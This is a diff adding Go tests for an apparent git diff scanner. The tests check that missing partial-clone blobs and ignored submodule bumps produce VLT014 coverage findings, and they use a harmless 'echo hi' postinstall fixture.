+	writeFileSrc("package.json", `{"name":"app","version":"1.0.0"}`)
+	writeFileSrc("notes.txt", "v1\n")
+	mustGitSrc("add", ".")
+	mustGitSrc("commit", "-m", "base")
+
+	writeFileSrc("package.json", `{"name":"app","version":"1.0.1","scripts":{"postinstall":"echo hi"}}`)
+	writeFileSrc("notes.txt", "v2\n")
+	mustGitSrc("add", ".")
+	mustGitSrc("commit", "-m", "pr")
+
+	cloneDir := filepath.Join(t.TempDir(), "partial-clone")
+	fileURL := "file://" + filepath.ToSlash(srcDir)
+	if runtime.GOOS == "windows" && !strings.HasPrefix(fileURL, "file:///") {
+		fileURL = "file:///" + filepath.ToSlash(srcDir)
+	}
+	cloneCmd := exec.Command("git", "clone", "--filter=blob:none", "--no-checkout", fileURL, cloneDir)
+	if out, err := cloneCmd.CombinedOutput(); err != nil {
+		t.Skipf("git partial clone not supported by local git: %v\n%s", err, out)
+	}
+	// Configure per-protocol allow=always, which previously overrode `-c protocol.allow=never`.
+	cfgCmd := exec.Command("git", "-C", cloneDir, "config", "protocol.file.allow", "always")
+	if out, err := cfgCmd.CombinedOutput(); err != nil {
+		t.Fatalf("configure protocol.file.allow: %v\n%s", err, out)
+	}
+
+	// Reading an existing blob whose promisor object is missing must NOT return ErrFileNotFound.
+	if _, err := ReadFileAtRef(cloneDir, "HEAD", "package.json"); err == nil {
+		t.Fatalf("expected offline ReadFileAtRef on partial clone to fail without lazy-fetching")
+	} else if errors.Is(err, ErrFileNotFound) {
+		t.Fatalf("expected missing promisor object error, not ErrFileNotFound: %v", err)
+	} else if !errors.Is(err, ErrMissingGitObject) {
+		t.Fatalf("expected ErrMissingGitObject, got: %v", err)
+	}
+
+	// Analyze must surface VLT014 incomplete-coverage findings for missing head blobs.
+	rng, err := ParseRange("HEAD~1..HEAD")
+	if err != nil {
+		t.Fatal(err)
+	}
+	res, err := Analyze(cloneDir, rng)
+	if err != nil {
+		t.Fatalf("Analyze on partial clone returned unexpected error: %v", err)
+	}
+	defer res.Close()
+
+	var sawPkgVLT014, sawNotesVLT014 bool
+	for _, f := range res.NewFindings {
+		if f.RuleID == "VLT014" && f.File == "package.json" {
+			sawPkgVLT014 = true
+		}
+		if f.RuleID == "VLT014" && f.File == "notes.txt" {
+			sawNotesVLT014 = true
+		}
+	}
+	if !sawPkgVLT014 || !sawNotesVLT014 {
+		t.Fatalf("expected VLT014 coverage findings for both package.json and notes.txt on partial clone (pkg=%v notes=%v), got %+v", sawPkgVLT014, sawNotesVLT014, res.NewFindings)
+	}
+}
+
+func TestSubmoduleIgnoreAllStillEmitsVLT014(t *testing.T) {
+	dir, mustGit, writeFile := initTestRepo(t)
+	writeFile("README.md", "v1\n")
+	mustGit("add", ".")
+	mustGit("commit", "-m", "c1")
+
+	getHead := func() string {
+		t.Helper()
+		cmd := exec.Command("git", "rev-parse", "HEAD")
+		cmd.Dir = dir
+		out, err := cmd.Output()
+		if err != nil {
+			t.Fatalf("rev-parse HEAD: %v", err)
+		}
+		return strings.TrimSpace(string(out))
+	}
+	c1 := getHead()
+
+	writeFile("README.md", "v2\n")
+	mustGit("add", ".")
+	mustGit("commit", "-m", "c2")
+	c2 := getHead()
+
+	// Add submodule with ignore = all in BOTH .gitmodules and .git/config (plus diff.ignoreSubmodules=all).
+	writeFile(".gitmodules", "[submodule \"vendor/submod\"]\n\tpath = vendor/submod\n\turl = https://example.com/sub.git\n\tignore = all\n")
+	mustGit("update-index", "--add", "--cacheinfo", "160000,"+c1+",vendor/submod")
+	mustGit("add", ".gitmodules")
+	mustGit("commit", "-m", "add ignored submodule")
+	mustGit("config", "submodule.vendor/submod.ignore", "all")
+	mustGit("config", "diff.ignoreSubmodules", "all")
+
+	// Bump submodule pointer to c2.
+	mustGit("update-index", "--cacheinfo", "160000,"+c2+",vendor/submod")
+	mustGit("commit", "-m", "bump ignored submodule")
+
+	rng, err := ParseRange("HEAD~1..HEAD")
+	if err != nil {
+		t.Fatal(err)
+	}
+	res, err := Analyze(dir, rng)
+	if err != nil {
+		t.Fatalf("Analyze ignored submodule bump failed: %v", err)
+	}
+	defer res.Close()
+
+	var sawSubmodVLT014 bool
+	for _, f := range res.NewFindings {
+		if f.RuleID == "VLT014" && f.Category == "coverage" && f.File == "vendor/submod" {
+			sawSubmodVLT014 = true
+		}
+	}
+	if !sawSubmodVLT014 {
+		t.Fatalf("expected VLT014 coverage finding for vendor/submod despite ignore=all, got %+v", res.NewFindings)
 	}
 }
